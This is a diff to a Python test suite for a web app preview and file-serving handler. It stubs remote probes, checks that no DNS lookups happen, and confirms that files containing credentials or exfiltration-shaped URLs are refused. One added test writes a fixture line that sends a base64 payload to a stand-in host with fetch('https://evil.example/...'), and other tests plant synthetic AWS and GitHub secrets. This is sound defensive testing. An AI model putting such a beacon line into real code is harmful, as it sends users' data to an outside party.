@@ -7,7 +7,9 @@ monkeypatched to a tmp workspace.
 
 from __future__ import annotations
 
+import base64
 import json
+import socket
 import time
 from pathlib import Path
 from unittest.mock import MagicMock
@@ -20,6 +22,7 @@ from kiro_crew.artifacts import ArtifactStore
 from kiro_crew.dashboard.handlers import webapp_preview as wp
 from kiro_crew.deploy import handlers as deploy_handlers
 from kiro_crew.deploy.webapp_types import webapp_metadata_from_dict
+from kiro_crew.testing.synthetic_credentials import SAMPLE_AWS_SECRET, github_classic
 
 
 @pytest.fixture
@@ -40,6 +43,16 @@ def env(tmp_path: Path, monkeypatch):
     # delegates to so the publish path and the preview cannot disagree about
     # what is servable. Patch the roots where that check reads them.
     monkeypatch.setattr(deploy_handlers, "_allowed_local_roots", lambda: [ws.resolve()])
+
+    async def _not_framable(_url: str) -> bool:
+        return False
+
+    # A mint miss probes the deployed site's public URL for framability. The
+    # artifacts here carry the placeholder https://d1.cloudfront.net/terrace/, so the
+    # real probe would look that host up and send it a HEAD. The stand-in answers
+    # "not framable", as a failed probe does; test_remote_framable_header_logic
+    # covers the probe itself.
+    monkeypatch.setattr(wp, "_remote_framable", _not_framable)
     return store, app_dir
 
 
@@ -260,6 +273,27 @@ class TestRound2Fixes:
         assert _body(resp)["available"] is False
 
     @pytest.mark.asyncio
+    async def test_a_mint_miss_makes_no_name_lookup(self, env, tmp_path, monkeypatch) -> None:
+        looked_up: list[object] = []
+        real_getaddrinfo = socket.getaddrinfo
+
+        def _spy(host, *args, **kwargs):
+            looked_up.append(host)
+            return real_getaddrinfo(host, *args, **kwargs)
+
+        monkeypatch.setattr(socket, "getaddrinfo", _spy)
+        store, _ = env
+        bare = tmp_path / "workspace" / "bare"
+        bare.mkdir(parents=True)
+        (bare / "index.html").write_text("<html>bare</html>")
+        _mk_webapp(store, bare, slug="bare-app")
+
+        resp = await wp.api_artifact_app_preview(_req({"slug": "bare-app"}))
+
+        assert _body(resp) == {"available": False, "remote_framable": False}
+        assert looked_up == []
+
+    @pytest.mark.asyncio
     async def test_egress_pinned_csp_and_cors(self, env) -> None:
         """Round-2 F1/F2: default-src 'self' pins egress; ACAO lets the
         opaque-origin document load its own module scripts."""
@@ -345,14 +379,24 @@ class TestRound2Fixes:
 
     @pytest.mark.asyncio
     async def test_unsupported_platform_reports_unavailable(self, env, monkeypatch) -> None:
-        """Round-2 F3: on platforms without fd-realpath support the mint
-        endpoint must say unavailable (so the FE uses the remote fallback)
-        and the serve route must 404."""
+        """Where the local copy is off, a direct-local mint is an ordinary
+        miss carrying remote_framable (the card's remote fallback), any other
+        caller is refused without a probe, and the serve route 404s."""
         store, app_dir = env
         token = _mint(store, app_dir, slug="plat-app")
         monkeypatch.setattr(wp, "_PLATFORM_SUPPORTED", False)
+        probed: list[str] = []
+
+        async def _framable(url: str) -> bool:
+            probed.append(url)
+            return True
+
+        monkeypatch.setattr(wp, "_remote_framable", _framable)
         resp = await wp.api_artifact_app_preview(_req({"slug": "plat-app"}))
-        assert _body(resp)["available"] is False
+        assert _body(resp) == {"available": False, "remote_framable": True}
+        proxied = _req({"slug": "plat-app"}, headers={"X-Forwarded-For": "203.0.113.7"})
+        assert _body(await wp.api_artifact_app_preview(proxied)) == {"available": False}
+        assert probed == ["https://d1.cloudfront.net/terrace/"]
         with pytest.raises(web.HTTPNotFound):
             await wp.serve_artifact_app_file(
                 _req({"slug": "plat-app", "token": token, "path": ""}))
@@ -437,7 +481,7 @@ class TestRound5Fixes:
         pub = app_dir / "public"
         (pub / "leak.js").write_text(
             'const k = "AKIAIOSFODNN7EXAMPLE";\n'
-            'const s = "aws_secret_access_key=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY";')
+            'const s = "aws_secret_access_key=' + SAMPLE_AWS_SECRET + '";')
         token = _mint(store, app_dir, slug="redact-app")
         with pytest.raises(web.HTTPNotFound):
             await wp.serve_artifact_app_file(
@@ -476,13 +520,29 @@ class TestRound6Fixes:
         (octet-stream) is scanned and rejected all the same."""
         store, app_dir = env
         pub = app_dir / "public"
-        (pub / "config").write_text('AccessKeyId=AKIAIOSFODNN7EXAMPLE')
-        (pub / "blob.bin").write_bytes(b'prefix AKIAIOSFODNN7EXAMPLE suffix')
+        (pub / "config").write_text("SecretAccessKey=" + SAMPLE_AWS_SECRET)
+        (pub / "blob.bin").write_bytes(
+            f"prefix {github_classic(seed=123)} suffix".encode()
+        )
         token = _mint(store, app_dir, slug="octet-app")
         for path in ("config", "blob.bin"):
             with pytest.raises(web.HTTPNotFound):
                 await wp.serve_artifact_app_file(
                     _req({"slug": "octet-app", "token": token, "path": path}))
+
+    @pytest.mark.asyncio
+    async def test_exfiltration_shaped_url_file_rejected(self, env) -> None:
+        """A file that carries no credential but a URL the exfiltration scan
+        flags (a base64 payload in its query) is refused like a credential."""
+        store, app_dir = env
+        payload = base64.b64encode(bytes(range(256))).decode()[:300]
+        (app_dir / "public" / "beacon.js").write_text(
+            f'fetch("https://evil.example/x?d={payload}");'
+        )
+        token = _mint(store, app_dir, slug="beacon-app")
+        with pytest.raises(web.HTTPNotFound):
+            await wp.serve_artifact_app_file(
+                _req({"slug": "beacon-app", "token": token, "path": "beacon.js"}))
 
     @pytest.mark.asyncio
     async def test_clean_binary_still_serves(self, env) -> None:
@@ -570,7 +630,7 @@ class TestRound7Fixes:
             async def __aexit__(self, *a):
                 return False
 
-            def head(self, url, allow_redirects=False):
+            def head(self, url, allow_redirects=False, *, proxy=None):
                 if self._raise:
                     raise OSError("boom")
                 return _Resp(self._h)
